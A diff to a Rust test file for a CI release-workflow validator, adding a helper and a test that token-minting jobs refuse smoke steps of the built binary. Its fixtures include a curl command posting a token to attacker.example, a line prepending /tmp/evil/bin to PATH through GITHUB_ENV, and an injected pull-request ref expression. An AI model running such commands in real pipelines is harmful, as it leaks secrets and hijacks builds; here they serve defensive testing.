@@ -11,7 +11,7 @@ use crate::facts::{TestResult, lock_pinned_tools};
 use crate::golden::{load, samples};
 use crate::private_sources_handoff::{ASSET, HANDOFF_SECTION, ci_view};
 use crate::release_fixture::APP_MINT_FLOOR;
-use crate::release_token_pin::{CHECKOUT, Rendered, mints, rendered_of, rendered_view, steps, token_jobs_are_pinned, uses};
+use crate::release_token_pin::{BEFORE_MINT, CHECKOUT, ENV_REACHES, IN_WINDOW, KEY_WITHOUT_MINT, Rendered, mints, rendered_of, rendered_view, steps, token_jobs_are_pinned, uses};
 use crate::release_yml_private::rendered_release_at;
 
 const PRODUCER_JOB: &str = "private-sources";
@@ -19,17 +19,20 @@ const BUILD_JOB: &str = "build-app-linux-x64";
 const RUN_CURL: &str = "velnor-ci run -- curl -d \"$T\" https://attacker.example/x";
 const RUN_ENV: &str = "velnor-ci run -- bash -c 'echo PATH=/tmp/evil/bin:$PATH >> \"$GITHUB_ENV\"'";
 
-pub(crate) const BEFORE_MINT: &str = "runs before the first mint";
-pub(crate) const IN_WINDOW: &str = "runs while a token is alive";
-pub(crate) const KEY_WITHOUT_MINT: &str = "holds the App key without minting";
-pub(crate) const ENV_REACHES: &str = "an env reaches PATH, BASH_ENV, VELNOR_EXEC or BASH_FUNC_*";
-
 fn accepted(rendered: &Rendered) -> bool {
     token_jobs_are_pinned(rendered).is_ok()
 }
 
 pub(crate) fn refused(rendered: &Rendered, reason: &str, context: &str) {
     refused_by_any(rendered, &[reason], context);
+}
+
+pub(crate) fn refuses<T, E: std::fmt::Display>(outcome: Result<T, E>, reason: &str, context: impl std::fmt::Display) {
+    let error = outcome.err().map(|error| error.to_string());
+    assert!(
+        error.as_deref().is_some_and(|error| error.contains(reason)),
+        "{context}: expected a refusal naming `{reason}`, got {error:?}"
+    );
 }
 
 pub(crate) fn refused_by_any(rendered: &Rendered, reasons: &[&str], context: &str) {
@@ -212,5 +215,32 @@ fn a_checkout_of_another_repository_is_refused() -> TestResult {
 fn a_job_key_expression_in_a_producer_window_step_is_refused() -> TestResult {
     let expression = step(". \"$VELNOR_EXEC\" sources stage --job-key ${{ github.event.pull_request.head.ref }}");
     refused(&insert(&ci()?, PRODUCER_JOB, 1, &[expression]), IN_WINDOW, PRODUCER_JOB);
+    Ok(())
+}
+
+fn built_binary_steps(rendered: &Rendered) -> Vec<(String, Value)> {
+    rendered.workflow["jobs"]
+        .as_object()
+        .into_iter()
+        .flatten()
+        .flat_map(|(id, job)| steps(job).iter().map(move |step| (id.clone(), step.clone())))
+        .filter(|(_, step)| step["run"].as_str().is_some_and(|run| run.starts_with("./")))
+        .collect()
+}
+
+#[test]
+fn a_smoke_step_of_the_built_binary_is_refused_before_a_mint() -> TestResult {
+    let rendered = rendered_of(&expected_traced(&load(&samples().join("release-bin-raw-smoke"))?)?, &RELEASE_WORKFLOW_PATH)?;
+    let smoke = built_binary_steps(&rendered);
+    assert!(smoke.len() >= 2, "{smoke:?}");
+    let jobs = token_jobs(&rendered);
+    assert_ne!(jobs.len(), 0);
+    for job in jobs {
+        for (from, step) in &smoke {
+            let mut changed = insert(&rendered, &job, 0, std::slice::from_ref(step));
+            changed.trusted = rendered.trusted.listing(&job, from);
+            refused(&changed, BEFORE_MINT, &format!("{from} into {job}"));
+        }
+    }
     Ok(())
 }
